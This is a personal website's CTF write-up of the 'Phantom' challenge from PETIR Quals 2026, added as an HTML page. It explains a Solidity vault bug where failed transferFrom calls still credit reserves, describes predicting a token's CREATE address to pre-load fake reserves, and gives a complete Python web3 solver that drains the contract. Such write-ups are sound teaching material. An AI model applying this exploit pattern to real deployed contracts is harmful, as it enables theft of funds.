@@ -1,0 +1,178 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Phantom | Writeup · Gregorius Ramothy</title>
+<meta name="description" content="Misc writeup from PETIR Quals 2026.">
+<meta name="theme-color" content="#14213d">
+<meta name="color-scheme" content="dark">
+<meta name="robots" content="noindex, nofollow">
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/css/style.css">
+<script>document.documentElement.classList.add("js");</script>
+<script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+
+<a class="skip-link" href="#content">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+
+<nav class="site-nav" aria-label="Primary">
+  <div class="wrap nav-inner">
+    <button class="menu-btn" id="menu-toggle" aria-label="Menu" aria-expanded="false" aria-controls="nav-links">
+      <span></span><span></span>
+    </button>
+    <div class="links" id="nav-links">
+      <a href="../index.html#experience">Experience</a>
+      <a href="../index.html#achievements">Achievements</a>
+      <a href="../index.html#writeups" aria-current="true">Writeups</a>
+      <a href="../index.html#skills">Skills</a>
+      <a href="../index.html#contact">Contact</a>
+    </div>
+  </div>
+</nav>
+
+<main id="content">
+<article class="wu-page wrap">
+  <p class="wu-back"><a href="../index.html#writeups">← All writeups</a></p>
+  <header class="wu-page-head">
+    <p class="label">PETIR Quals · 2026</p>
+    <h1>Phantom</h1>
+    <div class="wu-meta">
+      <span class="wu-cat">Misc</span><span class="wu-diff">medium</span>
+    </div>
+  </header>
+  <div class="wu-body">
+<p><em>The vault was built to be foolproof, verifying every transfer and tracking every reserve. Or so it thought?</em></p>
+<p><strong>Attachment:</strong> <code>phantom.zip</code> &amp; http://103.185.52.198:48334/
+<strong>Author:</strong> eyes &amp; bwe</p>
+<p><strong>Solution:</strong></p>
+<p>The goal is to drain the Phantom wallet. In <code>setup.sol</code>, the challenge is solved when <code>address(challenge).balance == 0</code>. But in <code>phantom.sol</code>, <code>withdraw</code> can only be called when <code>reserves[token] &gt;= 100 ether</code>. Because <code>launch()</code> deposits 1 token, I need to add 99 more tokens to <code>reserve[token]</code>.</p>
+<p><strong><code>phantom.sol</code></strong></p>
+<pre><code class="language-solidity">(bool success, ) = _token.call(data);
+require(success, &quot;transferFrom failed&quot;);
+reserves[_token] += _amount;
+</code></pre>
+<p>The bug is that the contract only checks that the call ran in the EVM. It does not check that the token transfer actually happened. So even if <code>transferFrom</code> fails, the deposit is still counted and added to the reserves. We can use this to fake a reserve for the token before it is launched.</p>
+<p>But if the token is not launched yet, how do we know its address? An address created with <code>CREATE</code> is deterministic: it depends on the deployer and its nonce. Here the deployer is the <code>Setup</code> contract, because <code>new Token()</code> is called there. So the question is: at which nonce does <code>Setup</code> create the token?</p>
+<p>Reference: https://rareskills.io/post/ethereum-address-derivation#how-to-predict-contract-address-using-create2</p>
+<pre><code class="language-solidity">constructor() payable {
+    challenge = new Phantom{value: 100 ether}();
+}
+</code></pre>
+<p><code>Setup</code> deploys <code>Phantom</code> first in the constructor, so <code>Phantom</code> is at nonce 1 and <code>Token</code> is created at nonce 2. From the <code>Setup</code> address and nonce 2, I can compute the token address before the token exists.</p>
+<p>After I predicted the address, I used the bug: deposit 99 ether to the predicted address before launch. Then after <code>launch()</code>, <code>Setup</code> deposits 1 ether. The total reserve becomes 100 ether, so I can call <code>withdraw()</code>.</p>
+<p><strong><code>solver.py</code></strong></p>
+<pre><code class="language-python">import os
+from foundpy import *
+from web3 import Web3
+from eth_utils import keccak
+import rlp
+
+def as_address(value):
+    if isinstance(value, str):
+        if value.startswith(&quot;0x&quot;) and len(value) == 42:
+            return Web3.to_checksum_address(value)
+        if value.startswith(&quot;0x&quot;) and len(value) == 66:
+            return Web3.to_checksum_address(&quot;0x&quot; + value[-40:])
+    if isinstance(value, (bytes, bytearray)):
+        return Web3.to_checksum_address(&quot;0x&quot; + bytes(value)[-20:].hex())
+    # HexBytes behaves fine with bytes()
+    return Web3.to_checksum_address(&quot;0x&quot; + bytes(value)[-20:].hex())
+
+def as_uint(value):
+    if isinstance(value, int):
+        return value
+    if isinstance(value, str):
+        return int(value, 0)
+    return int.from_bytes(bytes(value), &quot;big&quot;)
+
+def as_bool(value):
+    if isinstance(value, bool):
+        return value
+    if isinstance(value, str):
+        return value.lower() == &quot;true&quot; or value == &quot;1&quot;
+    if isinstance(value, int):
+        return value != 0
+    return int.from_bytes(bytes(value), &quot;big&quot;) != 0
+
+def predict_create_address(deployer, nonce):
+    deployer_bytes = bytes.fromhex(deployer[2:].lower())
+    encoded = rlp.encode([deployer_bytes, nonce])
+    return Web3.to_checksum_address(&quot;0x&quot; + keccak(encoded)[12:].hex())
+
+# Prefer environment variables so secrets don't live in the file.
+RPC_URL = os.getenv(&quot;RPC_URL&quot;, &quot;&quot;)
+PRIVKEY = os.getenv(&quot;PRIVKEY&quot;, &quot;&quot;)
+SETUP_CONTRACT_ADDR = os.getenv(&quot;SETUP_CONTRACT_ADDR&quot;, &quot;&quot;)
+WALLET_ADDR = os.getenv(&quot;WALLET_ADDR&quot;, &quot;&quot;)
+
+def main():
+    assert RPC_URL, &quot;Set RPC_URL first&quot;
+    assert PRIVKEY, &quot;Set PRIVKEY first&quot;
+    assert SETUP_CONTRACT_ADDR, &quot;Set SETUP_CONTRACT_ADDR first&quot;
+    assert WALLET_ADDR, &quot;Set WALLET_ADDR first&quot;
+    config.setup(
+        rpc_url=RPC_URL,
+        privkey=PRIVKEY,
+    )
+    print(&quot;[*] Launching challenge token if needed...&quot;)
+    print(&quot;[*] Reading challenge address...&quot;)
+    challenge_addr = as_address(cast.call(SETUP_CONTRACT_ADDR, &quot;challenge()&quot;))
+    print(f&quot;[+] challenge: {challenge_addr}&quot;)
+    print(&quot;[*] Checking whether token is already launched...&quot;)
+    token_addr = as_address(cast.call(challenge_addr, &quot;token()&quot;))
+    print(f&quot;[+] current token slot: {token_addr}&quot;)
+    zero_addr = &quot;0x0000000000000000000000000000000000000000&quot;
+    if token_addr != zero_addr:
+        raise RuntimeError(
+            &quot;This instance is already launched. The intended exploit must deposit &quot;
+            &quot;to the predicted token address before launch(), so you need a fresh instance.&quot;
+        )
+    predicted_token = predict_create_address(Web3.to_checksum_address(SETUP_CONTRACT_ADDR), 2)
+    print(f&quot;[+] predicted token address: {predicted_token}&quot;)
+    print(&quot;[*] Reading current reserve at predicted token address...&quot;)
+    current_reserve = as_uint(cast.call(challenge_addr, &quot;reserves(address)&quot;, predicted_token))
+    print(f&quot;[+] reserve[predicted_token]: {current_reserve}&quot;)
+    prelaunch_target = 99 * 10**18
+    if current_reserve &lt; prelaunch_target:
+        need = prelaunch_target - current_reserve
+        print(f&quot;[*] Depositing fake reserve before launch: {need}&quot;)
+        tx = cast.send(challenge_addr, &quot;deposit(address,uint256)&quot;, predicted_token, need)
+        print(f&quot;[+] prelaunch deposit tx: {tx}&quot;)
+    else:
+        print(&quot;[*] Prelaunch reserve already enough, skipping deposit&quot;)
+    print(&quot;[*] Launching challenge token...&quot;)
+    tx = cast.send(SETUP_CONTRACT_ADDR, &quot;launch()&quot;)
+    print(f&quot;[+] launch tx: {tx}&quot;)
+    print(&quot;[*] Withdrawing ETH...&quot;)
+    tx = cast.send(challenge_addr, &quot;withdraw(address)&quot;, WALLET_ADDR)
+    print(f&quot;[+] withdraw tx: {tx}&quot;)
+    print(&quot;[*] Checking solved status...&quot;)
+    solved = as_bool(cast.call(SETUP_CONTRACT_ADDR, &quot;isSolved()&quot;))
+    print(f&quot;[+] isSolved: {solved}&quot;)
+
+if __name__ == &quot;__main__&quot;:
+    main()
+</code></pre>
+<p><strong>Flag:</strong> <code>PETIR{b3tter_ch3ck_your_c4lls}</code></p>
+  </div>
+  <nav class="wu-pager" aria-label="Writeups">
+    <a class="wu-pager-link wu-prev" href="petir-quals-2026-petir-antivirus.html"><span>← Previous</span>petir antivirus</a>
+    <a class="wu-pager-link wu-next" href="petir-quals-2026-plain-texts-are-boring.html"><span>Next →</span>plain texts are boring</a>
+  </nav>
+  <p class="wu-source">Source: <a href="https://github.com/rem0vegg/writeups/blob/main/2026/REGEN2026/misc/Phantom%20-%20medium.md" target="_blank" rel="noopener noreferrer">view the markdown on GitHub ↗</a></p>
+</article>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <span>© <span id="year">2026</span> Gregorius Ramothy Lumban Raja</span>
+    <span>Jakarta, Indonesia</span>
+    <a href="../index.html#top">Top ↑</a>
+  </div>
+</footer>
+
+</body>
+</html>
